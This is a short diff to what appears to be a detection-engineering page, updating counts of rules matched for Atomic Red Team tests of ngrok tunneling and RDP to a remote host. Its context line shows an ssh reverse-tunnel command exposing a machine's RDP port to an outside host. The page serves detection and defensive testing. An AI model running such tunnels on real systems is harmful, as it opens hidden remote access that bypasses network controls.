@@ -175,8 +175,8 @@ ssh.exe -N -R 13389:127.0.0.1:3389 nobody@192.0.2.10
 
 | Atomic Red Team test | Rules matched |
 | --- | --- |
-| [run ngrok](https://detection.studio/labs/replay?test=T1572-4) | 8, up to high |
-| [RDP to Remote Host](https://detection.studio/labs/replay?test=T1021.001-1), 0:15 video | 8, up to medium |
+| [run ngrok](https://detection.studio/labs/replay?test=T1572-4) | 6, up to high |
+| [RDP to Remote Host](https://detection.studio/labs/replay?test=T1021.001-1), 0:15 video | 4, up to medium |
 
 ## Sigma rules on GitHub
 
